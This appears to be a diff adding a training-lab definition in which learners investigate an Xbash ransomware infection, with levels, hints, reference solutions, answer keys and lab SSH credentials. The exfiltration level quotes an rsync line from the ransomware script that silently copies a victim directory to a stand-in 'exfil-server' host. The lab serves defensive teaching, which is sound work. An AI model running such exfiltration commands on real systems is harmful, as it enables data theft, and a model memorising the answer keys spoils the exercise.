@@ -1,0 +1,181 @@
+{
+  "title": "2026-12-01_Xbash_Ransomware_Investigation_acb",
+  "description": "Investigate an Xbash ransomware attack on a victim machine, understand the malware's behavior, and gather evidence for further analysis.",
+  "prerequisites": [
+    "Basic knowledge of Unix/Linux",
+    "Basic networking knowledge"
+  ],
+  "outcomes": [
+    "Understanding ransomware behavior",
+    "Identifying C2 server ports",
+    "Analyzing ransomware scripts"
+  ],
+  "state": "UNRELEASED",
+  "show_stepper_bar": true,
+  "levels": [
+    {
+      "title": "Introduction",
+      "level_type": "INFO_LEVEL",
+      "order": 0,
+      "estimated_duration": 0,
+      "minimal_possible_solve_time": null,
+      "content": "The victim machine was attacked by the Xbash ransomware. The attackers encrypted some files and left a ransom note behind. Your task is to investigate the attack, understand the malware's behavior, and gather evidence for further analysis."
+    },
+    {
+      "title": "Get Access",
+      "level_type": "ACCESS_LEVEL",
+      "order": 1,
+      "estimated_duration": 0,
+      "minimal_possible_solve_time": null,
+      "passkey": "start",
+      "cloud_content": "You have SSH access to the victim machine with the following credentials:\n- Hostname: 192.168.90.10\n- Username: cyrano\n- Password: cyrano\nType 'start' to proceed to the next level.",
+      "local_content": "You have SSH access to the victim machine with the following credentials:\n- Hostname: 192.168.90.10\n- Username: cyrano\n- Password: cyrano\nType 'start' to proceed to the next level."
+    },
+    {
+      "title": "Identify C2 Server Port",
+      "level_type": "TRAINING_LEVEL",
+      "order": 2,
+      "estimated_duration": 10,
+      "minimal_possible_solve_time": null,
+      "answer": "4443",
+      "answer_variable_name": null,
+      "content": "The attackers left a ransom note behind. Read this note and identify the C2 server port number used by the ransomware.",
+      "solution": "1. SSH into the victim machine:\n```bash\nssh cyrano@192.168.90.10\n```\n2. Navigate to the home directory of the user:\n```bash\ncd /home/cyrano\n```\n3. Read the ransom note:\n```bash\ncat RANSOM_NOTE.txt\n```\n4. Look for the line that mentions the C2 server port number. The relevant line is:\n```\n1. Connect to: c2-server:4443\n```\n5. The C2 server port number is `4443`.",
+      "solution_penalized": true,
+      "hints": [
+        {
+          "title": "Hint 1",
+          "content": "The ransom note contains information about how to contact the attackers. Look for the port number mentioned in the note.",
+          "hint_penalty": 0,
+          "order": 0
+        },
+        {
+          "title": "Hint 2",
+          "content": "The port number is mentioned in the context of connecting to the C2 server. Search for the term 'Connect to' in the ransom note.",
+          "hint_penalty": 1,
+          "order": 1
+        },
+        {
+          "title": "Hint 3",
+          "content": "The port number is a four-digit number. It is explicitly stated in the ransom note.",
+          "hint_penalty": 2,
+          "order": 2
+        }
+      ],
+      "incorrect_answer_limit": 10,
+      "attachments": [],
+      "max_score": 10,
+      "variant_answers": false,
+      "reference_solution": [
+        {
+          "state_name": "read_ransom_note",
+          "prereq_state": [],
+          "cmd": "cat /home/cyrano/RANSOM_NOTE.txt",
+          "cmd_type": "bash-command",
+          "cmd_regex": "cat /home/cyrano/RANSOM_NOTE.txt",
+          "optional": false
+        }
+      ],
+      "expected_commands": [],
+      "commands_required": false
+    },
+    {
+      "title": "Identify Ransomware Script",
+      "level_type": "TRAINING_LEVEL",
+      "order": 3,
+      "estimated_duration": 10,
+      "minimal_possible_solve_time": null,
+      "answer": "/tmp/.crypt_agent",
+      "answer_variable_name": null,
+      "content": "The attacker left the ransomware script describing different steps performed by the ransomware malware. Identify this script.",
+      "solution": "1. SSH into the victim machine:\n```bash\nssh cyrano@192.168.90.10\n```\n2. Navigate to the `/tmp` directory:\n```bash\ncd /tmp\n```\n3. List all files, including hidden ones:\n```bash\nls -la\n```\n4. Look for the ransomware script. The script is named `.crypt_agent`.",
+      "solution_penalized": true,
+      "hints": [
+        {
+          "title": "Hint 1",
+          "content": "The ransomware script is likely to be in a common location for temporary files. Check the `/tmp` directory.",
+          "hint_penalty": 0,
+          "order": 0
+        },
+        {
+          "title": "Hint 2",
+          "content": "The script might be a hidden file. Use the `ls -la` command to list all files, including hidden ones.",
+          "hint_penalty": 1,
+          "order": 1
+        },
+        {
+          "title": "Hint 3",
+          "content": "The script name starts with a dot (.) and is related to cryptographic operations.",
+          "hint_penalty": 2,
+          "order": 2
+        }
+      ],
+      "incorrect_answer_limit": 10,
+      "attachments": [],
+      "max_score": 10,
+      "variant_answers": false,
+      "reference_solution": [
+        {
+          "state_name": "list_hidden_files",
+          "prereq_state": [],
+          "cmd": "ls -la /tmp",
+          "cmd_type": "bash-command",
+          "cmd_regex": "ls -la /tmp",
+          "optional": false
+        }
+      ],
+      "expected_commands": [],
+      "commands_required": false
+    },
+    {
+      "title": "Identify Exfiltration Destination",
+      "level_type": "TRAINING_LEVEL",
+      "order": 4,
+      "estimated_duration": 10,
+      "minimal_possible_solve_time": null,
+      "answer": "exfil-server:/var/exfil/victim/",
+      "answer_variable_name": null,
+      "content": "Analyze the ransomware script identified in the previous step to find the remote destination used to send files to the exfiltration server.",
+      "solution": "1. SSH into the victim machine:\n```bash\nssh cyrano@192.168.90.10\n```\n2. Navigate to the `/tmp` directory:\n```bash\ncd /tmp\n```\n3. Read the ransomware script:\n```bash\ncat .crypt_agent\n```\n4. Look for the `_exfil` function in the script. The relevant line is:\n```bash\nrsync -az --timeout=10 -e \"ssh -o StrictHostKeyChecking=no\" \"${TARGET}/\" exfil-server:/var/exfil/victim/ 2>/dev/null || true\n```\n5. The remote destination used to send files to the exfiltration server is `exfil-server:/var/exfil/victim/`.",
+      "solution_penalized": true,
+      "hints": [
+        {
+          "title": "Hint 1",
+          "content": "The remote destination is mentioned in the `_exfil` function of the ransomware script. Look for the `rsync` command.",
+          "hint_penalty": 0,
+          "order": 0
+        },
+        {
+          "title": "Hint 2",
+          "content": "The destination is specified as an argument to the `rsync` command. It includes the hostname and the path.",
+          "hint_penalty": 1,
+          "order": 1
+        },
+        {
+          "title": "Hint 3",
+          "content": "The destination path starts with `exfil-server:` and includes a directory path.",
+          "hint_penalty": 2,
+          "order": 2
+        }
+      ],
+      "incorrect_answer_limit": 10,
+      "attachments": [],
+      "max_score": 10,
+      "variant_answers": false,
+      "reference_solution": [
+        {
+          "state_name": "read_ransomware_script",
+          "prereq_state": [],
+          "cmd": "cat /tmp/.crypt_agent",
+          "cmd_type": "bash-command",
+          "cmd_regex": "cat /tmp/.crypt_agent",
+          "optional": false
+        }
+      ],
+      "expected_commands": [],
+      "commands_required": false
+    }
+  ],
+  "estimated_duration": 30,
+  "variant_sandboxes": false
+}
